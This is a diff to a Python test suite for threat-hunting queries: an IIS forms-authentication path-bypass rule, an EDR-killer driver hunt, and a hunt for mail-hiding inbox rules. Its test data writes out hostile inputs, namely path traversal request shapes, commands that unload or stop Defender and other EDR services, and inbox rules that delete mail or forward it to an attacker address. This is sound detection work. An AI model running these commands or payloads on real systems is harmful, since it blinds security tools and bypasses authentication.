@@ -168,6 +168,10 @@ def _pin(src, *lines):  # an emulator rule copied by hand must still be the quer
 def iis_signals(uri, query=""):
     spl = _read("spl/initial-access/nemesiis-iis-exploit-requests.spl")
     assert spl, "NemesIIS SPL hunt missing"
+    _pin(spl, "| eval nemesiis_score=sig_long + sig_multidot + sig_cookieless + sig_winsxs + sig_unicode",
+         "| eval is_206=if(status=206, 1, 0)",
+         "| eval iis2bleed=if(client_shortname_404=1 AND client_206>0 AND (sig_shortname_404=1 OR is_206=1), 1, 0)",
+         "    BY host, client, finding\n")
     full = f"{uri}?{query}"
     score = int(len(uri) > int(re.search(r"sig_long=if\(len\(uri\)>(\d+)", spl).group(1)))
     for name, field, rx in re.findall(r'eval (sig_\w+)=if\(match\((uri|full), "((?:[^"\\]|\\.)*)"\)', spl):
@@ -193,6 +197,49 @@ def test_iis2bleed_short_name_probe():
     rx = py(re.search(r'eval sig_shortname_404=if\(status=404 AND match\(uri, "((?:[^"\\]|\\.)*)"\)', spl).group(1))
     assert re.search(rx, "/WEB~1.CON") and re.search(rx, "/APP_DA~1/x")
     assert not re.search(rx, "/web.config") and not re.search(rx, "/about")
+
+
+def iis_forms_bypass(uri, query=""):  # CVE-2026-105519: its own rule, never part of nemesiis_score
+    spl = _read("spl/initial-access/nemesiis-iis-exploit-requests.spl")
+    m = re.search(r"^\| eval forms_bypass=if\((.*), 1, 0\)$", spl, re.M)
+    assert m, "forms_bypass rule missing"
+    _pin(spl, '| eval uri=coalesce(cs_uri_stem, uri_path, ""), query=coalesce(cs_uri_query, uri_query, "")\n| eval full=uri . "?" . query',
+         "    values(eval(if(forms_bypass=1, full, null()))) AS bypass_requests\n",
+         "| where nemesiis_score>=min_score OR sig_shortname_404=1 OR is_206=1 OR forms_bypass=1",
+         "| where nemesiis_score>=min_score OR iis2bleed=1 OR forms_bypass=1",
+         '| eval finding=if(forms_bypass=1, mvappend(finding, "IIS Forms auth path bypass shape (CVE-2026-105519)"), finding)',
+         'iis2bleed=1, "IIS2Bleed short-name probe + 206")')
+    code, rxs = _spl_expr(m.group(1))
+    return bool(eval(code, {"M": lambda v, i: bool(re.search(rxs[i], v)), "r": {"uri": uri, "full": f"{uri}?{query}"}}))
+
+
+def test_iis_forms_auth_bypass():
+    app = "/app/(X(A))/secret/h.ashx/"
+    for uri, query in ((app + "a/b/..", "\\..\\..\\WebResource.axd?id=7"),  # Microsoft's sample shape, split at the first '?'
+                       (app + "a/b/..", "\\..\\\\x\\\\WebResource.axd?id=7"),
+                       (app, "\\..\\..\\WebResource.axd?id=7"),  # traversal only in the query
+                       (app + "..", "-"),
+                       (app.lower() + "%2e%2e", "x"),
+                       (app, "%5c%2e%2e%5cWebResource.axd"),
+                       ("/app/%28x%28a%29%29/secret/h.ashx", "/../WebResource.axd"),
+                       ("/app/(S(A))/h.ashx", "%2f..\\x"),
+                       ("/app/(F(A))/h.ashx", "\\..%2fx")):
+        assert iis_forms_bypass(uri, query), (uri, query)
+    assert iis_signals(app, "\\..\\WebResource.axd?id=7")[0] < 2  # only the new rule sees it
+
+
+def test_iis_forms_auth_bypass_benign():
+    for uri, query in (("/WebResource.axd", "d=pynGkmcFUV13He1Qd6_TZA2&t=638286317720000000"),
+                       ("/(S(abc123def456))/page.aspx", "id=7"),
+                       ("/(X(1)S(abc123def456))/WebResource.axd", "d=abc&t=638286317720000000"),
+                       ("/(S(abc123def456))/login.aspx", "ReturnUrl=../default.aspx"),
+                       ("/(S(abc123def456))/search.aspx", "q=wait...what"),
+                       ("/download.aspx", "file=/a/../../web.config"),
+                       ("/app/page.aspx", "\\..\\..\\WebResource.axd"),
+                       ("/files/report(x(a)).pdf", "/../b"),  # not a segment of its own
+                       ("/page.aspx", "f=(x(a))/../b"),  # cookieless text only in the query
+                       ("/(X(1)S(abc))" + "/..." * 4 + "/default.aspx", "")):  # NemesIIS padding, not a traversal
+        assert not iis_forms_bypass(uri, query), (uri, query)
 
 
 # ---------- NemesIIS post-exploitation (CQL, Falcon) ----------
@@ -2528,6 +2575,964 @@ def test_vspc_spl_structure():
     _pin(spl, "| eventstats min(fail_t) AS first_fail BY host, agent_guid")  # the emulator groups by hand
     assert "sourcetype=" not in spl and 'source="*Sysmon/Operational"' in spl and 'source="*WinEventLog:Security"' in spl
     assert "ioc" not in spl.lower()  # no IOCs were published: behaviour only
+
+
+# ---------- TH-KQL-0011 EDR killer / vulnerable driver (Defender XDR) ----------
+EDRK_REL = "kql/defense-evasion/edr-killer-vulnerable-driver.kql"
+
+
+def _edrk_has_any(text, terms):  # KQL has_any: whole alphanumeric terms, case-insensitive
+    return any(re.search(rf"(?i)(?<![a-z0-9]){re.escape(t)}(?![a-z0-9])", text) for t in terms)
+
+
+def edrk_proc(cmd, t=0, dev="d1"):
+    return {"kind": "proc", "cmd": cmd, "t": t, "dev": dev}
+
+
+def edrk_svc(name, image, t=0, dev="d1", stype=1, full=False):
+    folder, _, file = image.rpartition("\\")
+    return {"kind": "svc", "name": name, "folder": image if full else folder, "file": file, "stype": stype, "t": t, "dev": dev}
+
+
+def edrk_drop(path, t=0, dev="d1", action="FileCreated"):
+    return {"kind": "drop", "path": path, "t": t, "dev": dev, "action": action}
+
+
+def edrk_kql(events, src=None):
+    """Emulate the EDR-killer KQL hunt; returns sorted [(signal, severity)]. t is minutes."""
+    kql = src or _read(EDRK_REL)
+    assert kql, "EDR killer KQL hunt missing"
+    rx = dict(re.findall(r'let (\w+Rx) = @"(.*?)";', kql))
+    filters, names, killers, words, excluded = (_kql_list(kql, n) for n in ("SecurityFilters", "SecurityNames", "KillerServices", "CommandWords", "ExcludedServices"))
+    window = int(re.search(r"let CorrWindow = (\d+)m;", kql).group(1))
+    _pin(kql,  # the rules below are copied by hand
+        '| where ProcessCommandLine has_any (CommandWords)',
+        'Filter = coalesce(extract(UnloadRx, 1, ProcessCommandLine), extract(InstancesRx, 1, ProcessCommandLine))',
+        'ProcessCommandLine contains "--kill-svc", "EDR-Killer Switch (--kill-svc)"',
+        'Filter in~ (SecurityFilters), "Security Filter Driver Unloaded or Detached"',
+        'ProcessCommandLine matches regex StopRx and (ProcessCommandLine has_any (SecurityNames) or ProcessCommandLine has_any (SecurityFilters)), "Security Service Stopped"',
+        '| where ActionType == "ServiceInstalled"',
+        'Fields = parse_json(tostring(AdditionalFields))',
+        'Image = iff(FolderPath endswith FileName, FolderPath, strcat(FolderPath, "\\\\", FileName))',
+        '| where not(ServiceName in~ (ExcludedServices))',
+        '| where ServiceName in~ (KillerServices) or (tostring(Fields.ServiceType) in ("1", "2") and not(Image matches regex DefenderDriverRx))',
+        'ServiceName in~ (KillerServices), "Known EDR-Killer Service"',
+        'Image matches regex UserPathRx, "Kernel Driver from User-Writable Path"',
+        '"Kernel Driver Installed")',
+        '| where ActionType in ("FileCreated", "FileRenamed") and FileName endswith ".sys"',
+        '| where Dropped matches regex UserPathRx and not(Dropped matches regex DefenderDriverRx)',
+        '| project DeviceId, DropTime = Timestamp, Dropped;',
+        'Dropped = iff(FolderPath endswith FileName, FolderPath, strcat(FolderPath, "\\\\", FileName))',
+        '    by Timestamp, DeviceId, DeviceName, Signal, Evidence, AccountName, InitiatingProcessFileName, InitiatingProcessCommandLine\n',
+        '| where isnotempty(Signal)\n| project Timestamp, DeviceId, DeviceName, Signal, Evidence = ProcessCommandLine,',
+        'ServiceName = tostring(Fields.ServiceName)',
+        '| project Timestamp, DeviceId, DeviceName, Signal, Evidence = strcat(ServiceName, " -> ", Image),',
+        'union Commands, Drivers\n| join kind=leftouter Drops on DeviceId\n',
+        'make_set_if(Dropped, Timestamp between (DropTime .. (DropTime + CorrWindow)), 10)',
+        'Strong = not(Signal in ("Security Service Stopped", "Kernel Driver Installed"))',
+        '| where Strong or array_length(DroppedDrivers) > 0',
+        'Signal == "Known EDR-Killer Service" or (Strong and array_length(DroppedDrivers) > 0), "critical"',
+        'Signal == "Kernel Driver Installed", "medium"')
+    acts, drops, out = [], [], []
+    for e in events:
+        sig = None
+        if e["kind"] == "proc" and _edrk_has_any(e["cmd"], words):
+            m = re.search(rx["UnloadRx"], e["cmd"]) or re.search(rx["InstancesRx"], e["cmd"])
+            if "--kill-svc" in e["cmd"].lower():
+                sig = "EDR-Killer Switch (--kill-svc)"
+            elif m and m.group(1).lower() in filters:
+                sig = "Security Filter Driver Unloaded or Detached"
+            elif re.search(rx["StopRx"], e["cmd"]) and _edrk_has_any(e["cmd"], names + filters):
+                sig = "Security Service Stopped"
+        elif e["kind"] == "svc" and e["name"].lower() not in excluded:
+            image = e["folder"] if e["folder"].lower().endswith(e["file"].lower()) else e["folder"] + "\\" + e["file"]
+            if e["name"].lower() in killers:
+                sig = "Known EDR-Killer Service"
+            elif str(e["stype"]) in ("1", "2") and not re.search(rx["DefenderDriverRx"], image):
+                sig = "Kernel Driver from User-Writable Path" if re.search(rx["UserPathRx"], image) else "Kernel Driver Installed"
+        elif e["kind"] == "drop" and e["action"] in ("FileCreated", "FileRenamed") and e["path"].lower().endswith(".sys"):
+            if re.search(rx["UserPathRx"], e["path"]) and not re.search(rx["DefenderDriverRx"], e["path"]):
+                drops.append(e)
+        if sig:
+            acts.append((sig, e))
+    for sig, e in acts:
+        strong = sig not in ("Security Service Stopped", "Kernel Driver Installed")
+        dropped = any(d["dev"] == e["dev"] and 0 <= e["t"] - d["t"] <= window for d in drops)
+        if strong or dropped:
+            sev = "critical" if sig == "Known EDR-Killer Service" or (strong and dropped) else "medium" if sig == "Kernel Driver Installed" else "high"
+            out.append((sig, sev))
+    return sorted(out)
+
+
+EDRK_TEMP = "C:\\Users\\bob\\AppData\\Local\\Temp\\"
+EDRK_DRIVERS = "C:\\Windows\\System32\\drivers\\"
+EDRK_FILTER = "Security Filter Driver Unloaded or Detached"
+EDRK_USER = "Kernel Driver from User-Writable Path"
+
+
+def test_edr_killer_commands_alone():
+    for cmd, want in [
+        (r'"cmd.exe" /C cmd /c start /b C:\Windows\temp\e\systemkiller.exe once --kill-svc & schtasks /create /f /ru SYSTEM /tn WUCache', "EDR-Killer Switch (--kill-svc)"),
+        ("fltmc unload WdFilter", EDRK_FILTER),
+        (r'"C:\Windows\System32\fltMC.exe" unload "WdFilter"', EDRK_FILTER),
+        ("cmd.exe /c fltmc.exe  unload CSAgent", EDRK_FILTER),
+        ("fltmc detach WdFilter C:", EDRK_FILTER),
+        (r"reg delete HKLM\SYSTEM\CurrentControlSet\Services\WdFilter\Instances /f", EDRK_FILTER),
+        (r'reg.exe delete "HKLM\SYSTEM\ControlSet001\Services\MsSecFlt\Instances\MsSecFlt Instance" /f', EDRK_FILTER),
+        (r"powershell -c Remove-Item -Recurse HKLM:\SYSTEM\CurrentControlSet\Services\WdFilter\Instances", EDRK_FILTER),
+    ]:
+        assert edrk_kql([edrk_proc(cmd)]) == [(want, "high")], cmd
+
+
+def test_edr_killer_driver_services():
+    for e in [edrk_svc("SystemKiller", EDRK_TEMP + "KSLDriver.sys"), edrk_svc("DefenderKiller", EDRK_DRIVERS + "x.sys"), edrk_svc("SYSTEMKILLER", "x.sys", stype="")]:
+        assert edrk_kql([e]) == [("Known EDR-Killer Service", "critical")], e
+    for image in [r"C:\Users\Public\HWAuidoOs2Ec.sys", r"\??\C:\Users\Public\HWAuidoOs2Ec.sys", r"C:\Windows\Temp\a.sys", r"\SystemRoot\Temp\a.sys",
+                  r"C:\Users\ADMINI~1\AppData\Local\Temp\a.sys", r"C:\ProgramData\a.sys", r"\Device\HarddiskVolume3\ProgramData\x\a.sys",
+                  r"C:\Windows\System32\config\systemprofile\AppData\Local\Temp\a.sys", r"C:\PerfLogs\a.sys", r"C:\Windows\SystemTemp\abc.sys",
+                  # fake Defender folders
+                  r"C:\Users\Public\System32\drivers\wd\evil.sys", r"C:\Windows\Temp\system32\drivers\wd\KSLDriver.sys",
+                  r"C:\Users\Public\volume1\Windows\System32\drivers\wd\evil.sys", r"C:\Users\Public\Device\HarddiskVolume3\Windows\System32\drivers\wd\evil.sys",
+                  r"C:\Users\Public\volume1\ProgramData\Microsoft\Windows Defender\Platform\1\Drivers\evil.sys"]:
+        if image[0] == "C":
+            assert edrk_kql([edrk_drop(image), edrk_svc("svc", image, 29)]) == [(EDRK_USER, "critical")], image
+        for stype in (1, "1", 2, "2"):  # kernel driver, file system driver
+            for full in (False, True):  # FolderPath without and with the file name
+                assert edrk_kql([edrk_svc("HwAudio", image, stype=stype, full=full)]) == [(EDRK_USER, "high")], image
+
+
+def test_edr_killer_drop_then_followup():
+    drop = edrk_drop(EDRK_TEMP + "qwhzkd.sys")
+    for cmd in ["sc stop WinDefend", "sc delete WinDefend", r"sc.exe \\ws2 stop Sense", "sc config WinDefend start= disabled", "net stop WinDefend /y", 'net1 stop "Sophos Agent"',
+                "taskkill /f /im MsMpEng.exe", "taskkill.exe /IM CSFalconService.exe /F", "powershell Stop-Service -Name WinDefend -Force",
+                "powershell Set-Service WinDefend -StartupType Disabled", "sc stop WdFilter", "sc.exe config WdFilter start= disabled", "sc delete SentinelMonitor",
+                "net stop SysmonDrv", "powershell Stop-Process -Name MsMpEng -Force",
+                r"reg add HKLM\SYSTEM\CurrentControlSet\Services\WinDefend /v Start /t REG_DWORD /d 4 /f",
+                r'reg.exe add "HKLM\SYSTEM\CurrentControlSet\Services\WdFilter" /v "Start" /t REG_DWORD /d 0x4 /f']:
+        assert edrk_kql([drop, edrk_proc(cmd, 5)]) == [("Security Service Stopped", "high")], cmd
+        assert edrk_kql([edrk_proc(cmd, 5)]) == [], cmd  # never alone
+        assert edrk_kql([drop, edrk_proc(cmd, 29)]), cmd
+        assert edrk_kql([drop, edrk_proc(cmd, 31)]) == [], cmd  # outside the window
+        assert edrk_kql([drop, edrk_proc(cmd, 5, dev="d2")]) == [], cmd  # another device
+        assert edrk_kql([edrk_drop(EDRK_TEMP + "a.sys", 6), edrk_proc(cmd, 5)]) == [], cmd  # wrong order
+    assert edrk_kql([drop, edrk_svc("svc", EDRK_TEMP + "qwhzkd.sys", 1)]) == [(EDRK_USER, "critical")]
+    assert edrk_kql([drop, edrk_svc("svc", EDRK_DRIVERS + "qwhzkd.sys", 1)]) == [("Kernel Driver Installed", "medium")]
+    # many drops before one follow-up are still one row
+    assert len(edrk_kql([edrk_drop(EDRK_TEMP + f"{i}.sys") for i in range(50)] + [edrk_proc("sc stop WinDefend", 2)])) == 1
+
+
+def test_edr_killer_benign():
+    mpksl = r"C:\ProgramData\Microsoft\Windows Defender\Definition Updates\{0A1B}\MpKslDrv.sys"
+    vendor = edrk_drop(EDRK_TEMP + "vendor.sys")
+    for events in [
+        [edrk_svc("KslD", EDRK_DRIVERS + r"wd\KslD.sys")],
+        [edrk_svc("MpKsl0a1b2c3d", mpksl)],
+        [edrk_svc("MpKsl0a1b2c3d", mpksl.replace("C:", r"\Device\HarddiskVolume3").replace("MpKslDrv", "MpKsl0a1b2c3d"))],
+        [edrk_drop(r"C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26100.1-0\Drivers\WdFilter.sys"), edrk_svc("print", EDRK_DRIVERS + "print.sys", 2)],
+        [vendor],  # vendor installer, nothing else
+        [vendor, edrk_svc("KslD", EDRK_DRIVERS + r"wd\KslD.sys", 3), edrk_svc("MpKsl0a1b2c3d", mpksl, 4)],
+        [vendor, edrk_svc("KslD", r"system32\drivers\wd\KslD.sys", 3), edrk_svc("KslD", r"\SystemRoot\System32\drivers\wd\KslD.sys", 3),
+         edrk_svc("KslD", r"\??\C:\Windows\System32\drivers\wd\KslD.sys", 3), edrk_svc("WdFilter", EDRK_DRIVERS + r"wd\WdFilter.sys", 3, stype=2),
+         edrk_svc("KslD", r"\Device\HarddiskVolume3\Windows\System32\drivers\wd\KslD.sys", 3)],
+        [vendor, edrk_proc("fltmc instances -f WdFilter", 1), edrk_proc("powershell Stop-Process -Name notepad", 1),
+         edrk_proc(r"reg add HKLM\SYSTEM\CurrentControlSet\Services\WinDefend /v Start /t REG_DWORD /d 2 /f", 1),
+         edrk_proc(r"reg add HKLM\SYSTEM\CurrentControlSet\Services\Spooler /v Start /t REG_DWORD /d 4 /f", 1)],
+        [edrk_drop(mpksl), edrk_svc("print", EDRK_DRIVERS + "print.sys", 2)],
+        [edrk_drop(r"C:\Windows\System32\DriverStore\Temp\{1f}\nic.sys"), edrk_svc("nic", EDRK_DRIVERS + "nic.sys", 1)],  # PnP staging
+        [edrk_svc("nic", EDRK_DRIVERS + "nic.sys")],
+        [vendor, edrk_svc("agent", r"C:\ProgramData\Vendor\agent.exe", 1, stype=16), edrk_svc("agent", r"C:\ProgramData\Vendor\agent.exe", 1, stype="16")],
+        [edrk_drop(EDRK_TEMP + "vendor.sys", action="FileDeleted"), edrk_proc("sc stop WinDefend", 1)],
+        [vendor, edrk_proc("sc stop Spooler", 1), edrk_proc("net stop wuauserv", 1), edrk_proc("taskkill /im notepad.exe", 1),
+         edrk_proc("sc query WinDefend", 1), edrk_proc("sc config WinDefend start= auto", 1)],
+        [edrk_proc("sc stop Spooler")],
+        [edrk_proc("fltmc filters")], [edrk_proc("fltmc instances -f WdFilter")], [edrk_proc("fltmc unload ProcMon24")], [edrk_proc("fltmc load WdFilter")],
+        [edrk_proc(r"reg query HKLM\SYSTEM\CurrentControlSet\Services\WdFilter\Instances")],
+        [edrk_proc(r"reg delete HKLM\SYSTEM\CurrentControlSet\Services\OldBackupFlt\Instances /f")],
+    ]:
+        assert edrk_kql(events) == [], events
+    cpuz = edrk_svc("cpuz159", EDRK_TEMP + "cpuz159_x64.sys")
+    assert edrk_kql([cpuz]) and not edrk_kql([cpuz], _read(EDRK_REL).replace("let ExcludedServices = dynamic([]);", 'let ExcludedServices = dynamic(["CPUZ159"]);'))
+
+
+# ---------- T1564.008 inbox rule that hides mail (KQL) ----------
+INBOXRULE_KQL = "kql/defense-evasion/inbox-rule-hides-mail.kql"
+INBOXRULE_HIGH = ("Catch-All Rule with Junk Name Hides Mail", "high")
+INBOXRULE_UNPROVEN = ("Junk-Named Rule Hides Mail, Conditions or Name Not Confirmed", "medium")
+INBOXRULE_MOVE = ("Junk-Named Rule Moves Mail to Another Folder, No Conditions Logged", "medium")
+INBOXRULE_WORDS = ("Junk-Named Rule Hides Money or Security Mail", "medium")
+INBOXRULE_PUNCT = ("Punctuation-Named Rule Hides Selected Mail", "medium")
+INBOXRULE_NAMED = ("Catch-All Rule with Ordinary Name Hides Mail", "medium")
+
+
+def inboxrule_kql(op, props, user="v@x.com", kql=None):
+    """Emulate the hunt for one OfficeActivity row; props = the Name/Value pairs of Parameters or OperationProperties."""
+    kql = kql or _read(INBOXRULE_KQL)
+    assert kql, "inbox rule KQL hunt missing"
+    # \p{..} is RE2 only; Python's Unicode-aware [\W_] is the same set for these samples
+    rx = {k: v.replace(r"[^\p{L}\p{N}]", r"[\W_]") for k, v in re.findall(r'let (\w+Rx) = @"(.*?)";', kql)}
+    ops, allowed, delete_params = (_kql_list(kql, n) for n in ("RuleOps", "AllowedUsers", "DeleteParams"))
+    short = int(re.search(r"let ShortName = (\d+);", kql).group(1))
+    _pin(kql, "\n| where Operation in~ (RuleOps)", "\n| where not(UserId in~ (AllowedUsers))",
+         "\nlet Lookback = 14d;", "\n| where TimeGenerated >= ago(Lookback)\n", '\n| where OfficeWorkload =~ "Exchange"\n',
+         '\n| where tostring(Props.RuleOperation) !~ "RemoveMailboxRule"',
+         "\n| where isnotempty(Signal)\n", "extend PName = tostring(P.Name),", "Props = make_bag(bag_pack(PName, PValue)),",
+         "Folder = tostring(Props.MoveToFolder)\n",
+         'mv-apply P = todynamic(iff(Operation =~ "UpdateInboxRules", tostring(OperationProperties), Parameters)) on (',
+         r'PValue = trim(@"[\s\[\]{}]+", tostring(P.Value))',
+         'make_set_if(strcat(PName, "=", PValue), PName matches regex ConditionRx and strlen(PValue) > 1 and PValue !in~ ("False", "null"))',
+         'countif((PName in~ (DeleteParams) and PValue =~ "True") or (PName =~ "RuleActions" and replace_regex(PValue, FalseActionRx, "") matches regex "(?i)delete")) > 0',
+         r'coalesce(tostring(Props.Name), tostring(Props.RuleName), tostring(split(tostring(Props.Identity), "\\")[-1]))',
+         'strlen(RuleName) between (1 .. ShortName) or RuleName matches regex PunctuationRx',
+         'or (isempty(RuleName) and (bag_has_key(Props, "Name") or bag_has_key(Props, "RuleName")))',
+         "Hides = Deletes or Folder matches regex RareFolderRx",
+         "Moves = isnotempty(Folder) or tostring(Props.RuleActions) matches regex MoveActionRx",
+         'Confirmed = Operation =~ "New-InboxRule" or (Operation =~ "UpdateInboxRules" and isnotempty(RuleName))',
+         "CatchAll = array_length(Conditions) == 0",
+         'JunkName and CatchAll and Hides and Confirmed, "%s"' % INBOXRULE_HIGH[0],
+         'JunkName and CatchAll and Hides, "%s"' % INBOXRULE_UNPROVEN[0],
+         'JunkName and CatchAll and Moves, "%s"' % INBOXRULE_MOVE[0],
+         'JunkName and Hides and tostring(Conditions) matches regex HideWordRx, "%s"' % INBOXRULE_WORDS[0],
+         'RuleName matches regex PunctuationRx and Hides, "%s"' % INBOXRULE_PUNCT[0],
+         'CatchAll and Hides and Operation =~ "New-InboxRule", "%s"' % INBOXRULE_NAMED[0],
+         'Severity = iff(JunkName and CatchAll and Hides and Confirmed, "high", "medium")')
+    if op.lower() not in ops or user.lower() in allowed:
+        return None
+    bag = {k: re.sub(r"^[\s\[\]{}]+|[\s\[\]{}]+$", "", str(v)) for k, v in props.items()}
+    if bag.get("RuleOperation", "").lower() == "removemailboxrule":
+        return None
+    conds = [f"{k}={v}" for k, v in bag.items()
+             if re.search(rx["ConditionRx"], k) and len(v) > 1 and v.lower() not in ("false", "null")]
+    actions, folder = bag.get("RuleActions", ""), bag.get("MoveToFolder", "")
+    deletes = any(k.lower() in delete_params and v.lower() == "true" for k, v in bag.items()) \
+        or bool(re.search("(?i)delete", re.sub(rx["FalseActionRx"], "", actions)))
+    name = bag.get("Name") or bag.get("RuleName") or bag.get("Identity", "").split("\\")[-1]
+    junk = 1 <= len(name) <= short or bool(re.search(rx["PunctuationRx"], name)) or (not name and ("Name" in bag or "RuleName" in bag))
+    hides = deletes or bool(re.search(rx["RareFolderRx"], folder))
+    moves = bool(folder) or bool(re.search(rx["MoveActionRx"], actions))
+    new = op.lower() == "new-inboxrule"
+    confirmed = new or (op.lower() == "updateinboxrules" and bool(name))
+    if junk and not conds and hides:
+        return INBOXRULE_HIGH if confirmed else INBOXRULE_UNPROVEN
+    if junk and not conds and moves:
+        return INBOXRULE_MOVE
+    if junk and hides and re.search(rx["HideWordRx"], str(conds)):
+        return INBOXRULE_WORDS
+    if re.search(rx["PunctuationRx"], name) and hides:
+        return INBOXRULE_PUNCT
+    if not conds and hides and new:
+        return INBOXRULE_NAMED
+    return None
+
+
+def test_inbox_rule_kql_attacks():
+    new, set_, upd = "New-InboxRule", "Set-InboxRule", "UpdateInboxRules"
+    stop = {"StopProcessingRules": "True", "Force": "True", "AlwaysDeleteOutlookRulesBlob": "False"}
+    cases = [
+        # Reco: names a, c, cc, d, V and "..."; Delete, PermanentDelete or Move to Archive
+        *[(new, {"Name": n, "DeleteMessage": "True", **stop}, INBOXRULE_HIGH) for n in ("a", "c", "cc", "d", "V")],
+        (new, {"Name": "...", "MarkAsRead": "True", "DeleteMessage": "True", **stop}, INBOXRULE_HIGH),
+        (new, {"Name": "d", "PermanentDelete": "True", **stop}, INBOXRULE_HIGH),
+        (new, {"Name": "a", "MoveToFolder": "Archive", **stop}, INBOXRULE_HIGH),
+        ("new-inboxrule", {"Name": "a", "MoveToFolder": r"v@x.com:\Archive"}, INBOXRULE_HIGH),
+        (new, {"Name": ".......", "MoveToFolder": "RSS Feeds"}, INBOXRULE_HIGH),
+        (new, {"Name": "___", "MoveToFolder": r"v\RSS Subscriptions"}, INBOXRULE_HIGH),
+        (new, {"Name": "x", "MoveToFolder": "Conversation History"}, INBOXRULE_HIGH),
+        (new, {"Name": "x", "MoveToFolder": "Junk E-mail"}, INBOXRULE_HIGH),
+        (new, {"Name": "x", "MoveToFolder": "Deleted Items"}, INBOXRULE_HIGH),
+        (new, {"Name": "", "DeleteMessage": "True"}, INBOXRULE_HIGH),
+        (new, {"Name": "  ", "SoftDeleteMessage": "True"}, INBOXRULE_HIGH),
+        # not conditions: other actions, exceptions, conditions switched off, and values that match all mail
+        (new, {"Name": "a", "DeleteMessage": "True", "ForwardTo": "evil@example.net", "Mailbox": "v", "Priority": "1",
+               "MarkImportance": "Low", "ApplyCategory": "Red", "DomainController": "dc01"}, INBOXRULE_HIGH),
+        (new, {"Name": "a", "DeleteMessage": "True", "ExceptIfFrom": "evil@example.net"}, INBOXRULE_HIGH),
+        (new, {"Name": "a", "DeleteMessage": "True", "HasAttachment": "False", "From": ""}, INBOXRULE_HIGH),
+        (new, {"Name": "a", "DeleteMessage": "True", "FromAddressContainsWords": "@"}, INBOXRULE_HIGH),
+        # Outlook / Outlook on the web shape (Reco only)
+        (upd, {"RuleName": "cc", "RuleCondition": "", "RuleActions": "DeleteMessage; StopProcessingRules"}, INBOXRULE_HIGH),
+        (upd, {"RuleName": "c", "RuleActions": "PermanentDelete"}, INBOXRULE_HIGH),
+        (upd, {"RuleName": "V", "RuleCondition": "[]", "RuleActions": '[{"ActionType":"PermanentDelete"}]'}, INBOXRULE_HIGH),
+        (upd, {"RuleName": "V", "RuleActions": "MoveToFolder"}, INBOXRULE_MOVE),
+        (upd, {"RuleName": "", "RuleActions": "DeleteMessage"}, INBOXRULE_UNPROVEN),
+        # Set-InboxRule logs only what changed
+        (set_, {"Identity": r"v\a", "DeleteMessage": "True"}, INBOXRULE_UNPROVEN),
+        (set_, {"Identity": r"v\Newsletters", "Name": ".", "MoveToFolder": "Archive"}, INBOXRULE_UNPROVEN),
+        # localised folder name or a custom folder
+        (new, {"Name": "a", "MoveToFolder": "Archiv"}, INBOXRULE_MOVE),
+        # junk name with conditions that hide replies about money or passwords
+        (new, {"Name": "..", "SubjectOrBodyContainsWords": "invoice;payment;password", "DeleteMessage": "True"}, INBOXRULE_WORDS),
+        (upd, {"RuleName": "z", "RuleCondition": "SubjectContains: MFA", "RuleActions": "DeleteMessage"}, INBOXRULE_WORDS),
+        *[(new, {"Name": "z", "SubjectContainsWords": f"your {w} now", "DeleteMessage": "True"}, INBOXRULE_WORDS)
+          for w in ("invoice", "payment", "payroll", "password", "phishing", "fraud", "hacked", "wire", "bank", "MFA")],
+        # punctuation-only name aimed at one supplier or topic
+        (new, {"Name": ".", "From": "ap@supplier.com", "MoveToFolder": "RSS Feeds", "MarkAsRead": "True", **stop}, INBOXRULE_PUNCT),
+        (new, {"Name": "..", "FromAddressContainsWords": "supplier.com", "DeleteMessage": "True"}, INBOXRULE_PUNCT),
+        (new, {"Name": ".", "SubjectOrBodyContainsWords": "remittance;ACH;W-2", "MoveToFolder": "Conversation History"}, INBOXRULE_PUNCT),
+        # ordinary name, everything deleted
+        (new, {"Name": "Mail cleanup", "DeleteMessage": "True"}, INBOXRULE_NAMED),
+        (new, {"Name": "Newsletters", "MoveToFolder": "RSS Feeds"}, INBOXRULE_NAMED),
+    ]
+    for op, props, want in cases:
+        assert inboxrule_kql(op, props) == want, (op, props, inboxrule_kql(op, props))
+
+
+def test_inbox_rule_kql_benign():
+    cases = [
+        ("New-InboxRule", {"Name": "Newsletters", "From": "news@example.com", "MoveToFolder": "Newsletters"}),
+        ("UpdateInboxRules", {"RuleOperation": "RemoveMailboxRule", "RuleName": "a", "RuleActions": '[{"ActionType":"Delete"}]'}),  # clean-up
+        ("New-InboxRule", {"Name": "Newsletters", "From": "news@example.com", "MoveToFolder": "Archive"}),
+        ("New-InboxRule", {"Name": "move all to Projects", "MoveToFolder": "Projects"}),
+        ("New-InboxRule", {"Name": "a", "DeleteMessage": "False", "MarkAsRead": "True"}),
+        ("New-InboxRule", {"Name": "Read all", "DeleteMessage": "False"}),
+        ("UpdateInboxRules", {"RuleName": "a", "RuleActions": "DeleteMessage=False; MarkAsRead=True"}),
+        ("UpdateInboxRules", {"RuleName": "a", "RuleActions": "DeleteMessage: False"}),
+        ("New-InboxRule", {"Name": "HR", "FromAddressContainsWords": "hr@example.com", "MoveToFolder": "Archive"}),
+        ("New-InboxRule", {"Name": ".", "From": "ap@supplier.com", "MoveToFolder": "Suppliers"}),  # not a hiding folder
+        ("New-InboxRule", {"Name": "CI", "SubjectContainsWords": "build passed", "DeleteMessage": "True"}),
+        ("New-InboxRule", {"Name": "Рассылка", "From": "news@example.com", "DeleteMessage": "True"}),  # not punctuation
+        ("New-InboxRule", {"Name": "Project mail", "MoveToFolder": "Project Archive"}),
+        ("New-InboxRule", {"Name": "vip", "MarkImportance": "High"}),
+        ("New-InboxRule", {"FromMessageId": "AAMk123", "DeleteMessage": "True"}),
+        # a named rule changed later: its conditions are simply not in the log
+        ("Set-InboxRule", {"Identity": r"v\Newsletters", "DeleteMessage": "True"}),
+        ("Set-InboxRule", {"Identity": r"v\17012345678901234567", "MoveToFolder": "Archive"}),
+        ("Set-InboxRule", {"DeleteMessage": "True"}),  # name not logged is not an empty name
+        ("UpdateInboxRules", {"RuleActions": "DeleteMessage"}),
+        ("UpdateInboxRules", {"RuleName": "Newsletters", "RuleActions": "DeleteMessage"}),
+        ("Remove-InboxRule", {"Identity": r"v\a"}),
+    ]
+    for op, props in cases:
+        assert inboxrule_kql(op, props) is None, (op, props, inboxrule_kql(op, props))
+    # allowlisted migration service account
+    attack = ("New-InboxRule", {"Name": "a", "DeleteMessage": "True"})
+    kql = _read(INBOXRULE_KQL).replace("let AllowedUsers = dynamic([]);", 'let AllowedUsers = dynamic(["svc-migrate@x.com"]);')
+    assert inboxrule_kql(*attack, user="SVC-Migrate@x.com", kql=kql) is None
